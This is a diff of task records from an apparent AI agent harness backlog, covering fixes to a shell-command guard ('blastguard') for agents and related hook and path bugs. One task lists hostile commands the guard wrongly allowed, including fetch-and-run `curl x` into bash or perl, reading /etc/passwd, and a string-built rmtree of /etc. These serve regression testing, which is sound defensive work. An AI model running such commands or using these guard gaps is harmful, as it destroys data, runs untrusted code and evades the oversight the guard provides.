@@ -120105,3 +120105,176 @@ rev = "5f8d005e1a71f469d5ecaefdfa64287110f5dfc2"
 kind = "not-executed"
 executed = false
 note = "RED was NOT executed: backlog done's RED run was abolished by user ruling 2026-11-08 (「backlog doneのRED実行はそもそも全面廃止でいい」); rev is the caller's claim, resolved to a commit and checked to be an ancestor of HEAD, never run"
+
+[[task]]
+id = "c56a1965"
+title = "injectguard 統合の第 2 段（want 8c98d7ab）はユーザーの patch 適用待ち: .githooks/pre-commit の差し替え patch を当てたあと Python ゲートを消す"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = ["p2"]
+touched_files = []
+status = "done"
+notes = "verdict-a5ca R59-3 / R60-2: hook は版を検査しないので rollout（0.1.14 以上）を先に済ませること。"
+created_at = 1798061317
+updated_at = 1798119713
+weight = 0.0
+issue_number = 2228
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2228"
+issue_closed_at = 1798119716
+rev = 1
+untestable = "ユーザー裁定 2026-12-24「Rust に統合、最後の差し替えは私がやる (推奨)」。.githooks/pre-commit と scripts/check-*.py は blastguard Q4 で model が書き換えられない。patch は /private/tmp/claude-502/-Users-yuki-src-harness/efe84509-4456-48d0-98da-2662f1521e38/scratchpad/injectguard-switch.patch（6148396df で git apply --check 0、適用後 test_precommit_hook.py 18 passed、injectguard 0.1.17 を rollout 済み）。適用後に parity テストを fixture 化して Python スクリプトを消す"
+
+[task.closure]
+reason = "fixed"
+
+[task.closure.green]
+runner = "pytest"
+cmd = "python3 -m pytest scripts/test_precommit_hook.py -q"
+exit = 0
+passed = 18
+rev = "438cf2abbddefb6b2db6694afbd8f8fba3d12345"
+observed_at = 1798119681
+output_digest = "sha256:e00b95c6856afaaae53cdbfb201e78b341a621d2da2458f080f3cabd949c0106"
+excerpt = """
+............ [ 66%]
+......                                                                   [100%]
+18 passed, 60 subtests passed in 30.46s
+"""
+
+[task.closure.red]
+rev = "b177c4014a1304f5075909368e0d3912f47b58f5"
+kind = "not-executed"
+executed = false
+note = "RED was NOT executed: backlog done's RED run was abolished by user ruling 2026-11-08 (「backlog doneのRED実行はそもそも全面廃止でいい」); rev is the caller's claim, resolved to a commit and checked to be an ancestor of HEAD, never run"
+
+[[task]]
+id = "259a5836"
+title = "blastguard: シェル/インタプリタへ決まらないプログラムを流し込む形が allow — policy §0 (b) との fail-open の疑い (e55ff40d G3)"
+project = "/home/hiroyuki_nakayama/src/harness"
+project_unresolved = false
+tags = [
+    "blastguard",
+    "fail-open",
+    "p1",
+]
+touched_files = []
+status = "done"
+notes = """
+e55ff40d の G3(fail-open の疑い。blastguard-policy.md §0 (b)「何を実行するか決まらないもの: … `… | bash` などシェル・インタプリタへの流し込み」と、同文書後段の「判定不能も Allow」が食い違う)。
+現在 allow で、起点の制限側期待値のまま #[ignore = "RED: ..."] で残したテスト(crates/blastguard/tests/shell_parser_differential_corpus_20261115.rs): control_1732_perl_double_quoted_home (`perl -ne "print $HOME" /dev/null`)、control_1761_perl_double_quoted_cmdsub (`perl -pi -e "s/x/$(cat /etc/passwd)/" m.json`)、control_1781_bash_dup_fd3 (`bash <&3`)、control_1791_dup_target_real_expansion (`bash <&"$fd"`)、sanity_1791_twin_fd (`bash <&'$fd'`)。
+同族で allow(検証者の観測、テスト未作成): `bash <(curl x)`、`exec 3< <(curl x); bash <&3`、`perl -e "$(curl x)"`。一方 `curl x | bash` と `curl x | perl` は deny。
+人間の判断待ち: fde pending p-cc336691(deny に直す〈推奨〉か allow で確定か)。deny に直すなら ignore を外して実装を直す。allow で確定なら期待値を再アンカー。
+python stdin の `exec(...rmtree("/e"+"tc"))` も allow(文字列連結で system パスを組む形。検証者の観測)。"""
+created_at = 1798078896
+updated_at = 1798133057
+weight = 0.0
+rev = 1
+
+[task.repro]
+outcome = "reproduced"
+cmd = "cargo test -p blastguard --test shell_parser_differential_corpus_20261115 -- --ignored --exact control_1781_bash_dup_fd3"
+rev = "8ef68a26b661c67246323a9fb85a079fbc86a2de"
+observed_at = 1798078896
+detail = """
+exit 101: ILED. 0 passed; 1 failed; 0 ignored; 0 measured; 113 filtered out; finished in 1.68s
+
+    Finished `test` profile [unoptimized + debuginfo] target(s) in 0.99s
+     Running tests/shell_parser_differential_corpus_20261115.rs (target/debug/deps/shell_parser_differential_corpus_20261115-c3b738047bed9bd6)
+error: test failed, to rerun pass `-p blastguard --test shell_parser_differential_corpus_20261115`"""
+
+[task.closure]
+reason = "fixed"
+
+[task.closure.green]
+runner = "cargo-test"
+cmd = "cargo test -p blastguard --test interp_feed_259a5836_20261225"
+exit = 0
+passed = 13
+rev = "6f81f615016756051a0f002cb439df8827673ae5"
+observed_at = 1798133037
+output_digest = "sha256:d5382a0c0c2d441f4c842a83c86dbf432632befd3b59a86f9b46b76665dcbc80"
+excerpt = """
+
+running 13 tests
+test allow_bash_n_syntax_check ... ok
+test allow_echo_pipe_cat ... ok
+test allow_perl_ne_print_file ... ok
+test allow_bash_repo_script ... ok
+test deny_exec_fd3_procsub_then_bash_dup ... ok
+test deny_bash_procsub_curl ... ok
+test deny_perl_e_cmdsub_curl ... ok
+test deny_python3_c_cmdsub_curl ... ok
+test deny_ref_curl_pipe_bash ... ok
+test restrict_bash_dup_target_dq_var ... ok
+test restrict_bash_dup_fd3 ... ok
+test deny_python_stdin_string_built_etc_rmtree ... ok
+test deny_sh_c_cmdsub_curl ... ok
+
+test result: ok. 13 passed; 0 failed; 0 ignored; 0 measured; 0 filtered out; finished in 1.20s
+
+   Compiling harness-core v0.2.204 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/harness-core)
+   Compiling overwatch v0.2.153 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/overwatch)
+   Compiling blastguard v0.2.1986 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/blastguard)
+    Finished `test` profile [unoptimized + debuginfo] target(s) in 16.95s
+     Running tests/interp_feed_259a5836_20261225.rs (target/debug/deps/interp_feed_259a5836_20261225-ae0833776009100e)
+"""
+
+[task.closure.red]
+rev = "edc2258ae88d8f9bf06e01af890b328a8ab9c636"
+kind = "not-executed"
+executed = false
+note = "RED was NOT executed: backlog done's RED run was abolished by user ruling 2026-11-08 (「backlog doneのRED実行はそもそも全面廃止でいい」); rev is the caller's claim, resolved to a commit and checked to be an ancestor of HEAD, never run"
+
+[[task]]
+id = "1c955229"
+title = "next --claim の昇格: pinned store で want.project を正規化せず比較し、symlink/linked worktree/'.' の want が対象外になり p2 が claim される"
+project = "/home/hiroyuki_nakayama/src/harness"
+project_unresolved = false
+tags = [
+    "backlog",
+    "want",
+    "p1",
+]
+touched_files = []
+status = "done"
+notes = ""
+created_at = 1797991184
+updated_at = 1798133067
+weight = 0.0
+rev = 1
+untestable = "レビュー F1（CONFIRMED, medium, 2026-12-23, commit 82363810f）。main.rs:1163-1165 'None => effective_project.as_deref().is_none_or(|e| store::project_matches(p, e))'、want add は project を正規化せず保存。store_dir 指定時のみ（この環境は未使用）。推奨: in_scope で canonicalize_project_with_marker、解決不能は claim 拒否、テスト追加。再現 probe: /tmp/claude-1000/s/334144410987/scratchpad/probe.py"
+
+[task.closure]
+reason = "fixed"
+
+[task.closure.green]
+runner = "cargo-test"
+cmd = "cargo test -p backlog --test want_project_normalize_1c955229_20261225"
+exit = 0
+passed = 5
+rev = "6f81f615016756051a0f002cb439df8827673ae5"
+observed_at = 1798133057
+output_digest = "sha256:fc46d9cc6adc1ba9035bc1e9f6685d8326058e06a77d388eb752f674da625eb4"
+excerpt = """
+
+running 5 tests
+test want_recorded_as_dot_from_repo_root_is_matched ... ok
+test want_recorded_as_linked_worktree_path_is_matched ... ok
+test control_want_recorded_as_canonical_repo_path_is_matched ... ok
+test want_recorded_via_symlink_is_matched ... ok
+test control_want_for_a_different_repo_is_not_promoted ... ok
+
+test result: ok. 5 passed; 0 failed; 0 ignored; 0 measured; 0 filtered out; finished in 0.96s
+
+   Compiling harness-core v0.2.204 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/harness-core)
+   Compiling parallelguard v0.1.63 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/parallelguard)
+   Compiling backlog v0.3.253 (/Users/yuki/src/.harness-worktrees/session-efe84509/crates/backlog)
+    Finished `test` profile [unoptimized + debuginfo] target(s) in 7.48s
+     Running tests/want_project_normalize_1c955229_20261225.rs (target/debug/deps/want_project_normalize_1c955229_20261225-d4797e0e89887a85)
+"""
+
+[task.closure.red]
+rev = "c194f97c2dccdef1ebf3c5761a264586908dae00"
+kind = "not-executed"
+executed = false
+note = "RED was NOT executed: backlog done's RED run was abolished by user ruling 2026-11-08 (「backlog doneのRED実行はそもそも全面廃止でいい」); rev is the caller's claim, resolved to a commit and checked to be an ancestor of HEAD, never run"
